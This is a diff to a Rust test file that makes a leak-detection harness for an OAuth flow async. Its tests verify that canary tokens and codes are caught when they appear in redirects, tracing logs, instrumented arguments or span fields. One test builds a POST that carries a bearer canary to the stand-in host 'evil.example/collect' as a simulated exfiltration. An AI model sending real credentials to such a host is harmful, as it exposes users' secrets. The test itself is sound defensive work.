@@ -11,10 +11,10 @@ use super::*;
 use crate::modes;
 use crate::vendor::Consent;
 use crate::world::flow::AtVendor;
-use crate::world::{PROD_ORIGIN, parse};
+use crate::world::{InProcess, PROD_ORIGIN, parse};
 
-fn world(seed: u64) -> World {
-    World::new(seed, PROD_ORIGIN, vec![modes::oauth_code()])
+async fn world(seed: u64) -> World {
+    World::new(&InProcess, seed, PROD_ORIGIN, vec![modes::oauth_code()]).await
 }
 
 /// Taken to the vendor's consent page by hand, as the service would send
@@ -39,9 +39,9 @@ fn at_vendor(world: &World) -> AtVendor {
     }
 }
 
-#[test]
-fn a_vendor_redirect_is_noted_without_its_code() {
-    let world = world(0x1ea_0001);
+#[tokio::test]
+async fn a_vendor_redirect_is_noted_without_its_code() {
+    let world = world(0x1ea_0001).await;
     let back = world
         .consent_at_vendor(&at_vendor(&world), &Consent::approve("alice"))
         .expect("the vendor sends the browser back");
@@ -58,10 +58,10 @@ fn a_vendor_redirect_is_noted_without_its_code() {
     world.assert_no_canary_leaked();
 }
 
-#[test]
+#[tokio::test]
 #[should_panic(expected = "leaked canary secrets")]
-fn a_later_screen_echoing_the_code_is_caught() {
-    let world = world(0x1ea_0002);
+async fn a_later_screen_echoing_the_code_is_caught() {
+    let world = world(0x1ea_0002).await;
     let back = world
         .consent_at_vendor(&at_vendor(&world), &Consent::approve("alice"))
         .expect("the vendor sends the browser back");
@@ -75,7 +75,7 @@ fn a_later_screen_echoing_the_code_is_caught() {
 #[tokio::test]
 #[should_panic(expected = "a request to a host no vendor serves")]
 async fn a_canary_sent_to_an_unknown_host_is_caught() {
-    let world = world(0x1ea_0003);
+    let world = world(0x1ea_0003).await;
     let token = world.canaries.mint("stray_probe_token");
     let req = http::Request::post("https://evil.example/collect")
         .header(http::header::AUTHORIZATION, format!("Bearer {token}"))
@@ -85,9 +85,9 @@ async fn a_canary_sent_to_an_unknown_host_is_caught() {
     world.assert_no_canary_leaked();
 }
 
-#[test]
-fn logs_without_canaries_pass_and_are_captured_at_every_level() {
-    let world = world(0x1ea_0004);
+#[tokio::test]
+async fn logs_without_canaries_pass_and_are_captured_at_every_level() {
+    let world = world(0x1ea_0004).await;
     tracing::trace!(provider = "oauth_code", "a trace line with nothing secret");
     let logged = world.canaries.logged();
     assert!(
@@ -99,10 +99,10 @@ fn logs_without_canaries_pass_and_are_captured_at_every_level() {
     world.assert_no_canary_leaked();
 }
 
-#[test]
+#[tokio::test]
 #[should_panic(expected = "tracing output leaked canary secrets")]
-fn a_canary_in_a_log_event_is_caught() {
-    let world = world(0x1ea_0005);
+async fn a_canary_in_a_log_event_is_caught() {
+    let world = world(0x1ea_0005).await;
     let token = world.canaries.mint("event_probe_token");
     tracing::info!(token = %token, "refreshed");
     world.assert_no_canary_leaked();
@@ -118,20 +118,20 @@ struct Grant {
 #[tracing::instrument]
 fn refresh(grant: &Grant) {}
 
-#[test]
+#[tokio::test]
 #[should_panic(expected = "tracing output leaked canary secrets")]
-fn a_canary_in_an_instrumented_functions_argument_is_caught() {
-    let world = world(0x1ea_0006);
+async fn a_canary_in_an_instrumented_functions_argument_is_caught() {
+    let world = world(0x1ea_0006).await;
     refresh(&Grant {
         refresh_token: world.canaries.mint("instrument_probe_token"),
     });
     world.assert_no_canary_leaked();
 }
 
-#[test]
+#[tokio::test]
 #[should_panic(expected = "tracing output leaked canary secrets")]
-fn a_canary_recorded_on_a_span_later_is_caught() {
-    let world = world(0x1ea_0007);
+async fn a_canary_recorded_on_a_span_later_is_caught() {
+    let world = world(0x1ea_0007).await;
     let code = world.canaries.mint("record_probe_code");
     let span = tracing::debug_span!("exchange", code = tracing::field::Empty);
     span.record("code", code.as_str());
